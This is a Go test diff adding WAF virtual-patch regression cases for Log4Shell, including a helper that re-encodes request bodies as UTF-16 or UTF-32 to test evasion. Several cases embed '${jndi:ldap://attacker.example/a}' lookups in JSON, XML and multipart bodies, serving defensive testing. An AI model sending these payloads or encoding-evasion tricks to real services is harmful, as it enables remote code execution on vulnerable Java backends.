@@ -8,6 +8,7 @@
 package app
 
 import (
+	"encoding/binary"
 	"net/http"
 	"strings"
 	"testing"
@@ -15,6 +16,29 @@ import (
 
 	"github.com/footprintai/containarium/internal/caddytest"
 )
+
+const jsonLookup = `{"name":"${jndi:ldap://attacker.example/a}"}`
+
+// wideBody re-encodes ASCII s as UTF-16 (width 2) or UTF-32 (width 4), with a
+// byte order mark when bom is set.
+func wideBody(s string, width int, bigEndian, bom bool) string {
+	if bom {
+		s = string(rune(0xfeff)) + s
+	}
+	var b []byte
+	for _, r := range s {
+		unit := make([]byte, 4)
+		if bigEndian {
+			binary.BigEndian.PutUint32(unit, uint32(r))
+			unit = unit[4-width:]
+		} else {
+			binary.LittleEndian.PutUint32(unit, uint32(r))
+			unit = unit[:width]
+		}
+		b = append(b, unit...)
+	}
+	return string(b)
+}
 
 func TestWAFRealCaddy_VirtualPatch(t *testing.T) {
 	const patched, neighbour = "patched.waf.test", "neighbour.waf.test"
@@ -51,6 +75,13 @@ func TestWAFRealCaddy_VirtualPatch(t *testing.T) {
 			strings.NewReplacer("FILENAME", "${jndi:ldap://attacker.example/a}", "CONTENT", "hello").Replace(multipart)},
 		{"multipart file content", "multipart/form-data; boundary=XX",
 			strings.NewReplacer("FILENAME", "a.txt", "CONTENT", "${jndi:ldap://attacker.example/a}").Replace(multipart)},
+		// Whole-body re-encodings JSON and XML parsers decode on their own
+		// (#4118 re-review): all reached the backend before t:removeNulls.
+		{"UTF-16LE JSON, no BOM or charset", "application/json", wideBody(jsonLookup, 2, false, false)},
+		{"UTF-16BE JSON with a BOM", "application/json; charset=utf-16", wideBody(jsonLookup, 2, true, true)},
+		{"UTF-32BE JSON", "application/json", wideBody(jsonLookup, 4, true, false)},
+		{"UTF-16 XML", "application/xml",
+			wideBody(`<?xml version="1.0" encoding="UTF-16"?><a>${jndi:ldap://attacker.example/a}</a>`, 2, false, true)},
 	}
 
 	for _, tenant := range []struct {
@@ -70,6 +101,9 @@ func TestWAFRealCaddy_VirtualPatch(t *testing.T) {
 		}
 		c.Expect(t, hits, tenant.name+", JSON body with an ordinary escape", patched,
 			caddytest.Request(patched, "POST", "application/json", `{"price":"`+bs+`u00245"}`), http.StatusOK, true)
+		c.Expect(t, hits, tenant.name+", UTF-16 JSON with a template", patched,
+			caddytest.Request(patched, "POST", "application/json; charset=utf-16",
+				wideBody(`{"greeting":"hello ${name}, see ${url}"}`, 2, false, true)), http.StatusOK, true)
 		c.Expect(t, hits, tenant.name+", plain GET", patched, caddytest.Request(patched, "GET", "", ""), http.StatusOK, true)
 		c.Expect(t, hits, tenant.name+", Log4Shell to an unpatched host", neighbour, caddytest.Log4Shell(t, neighbour), http.StatusOK, true)
 	}
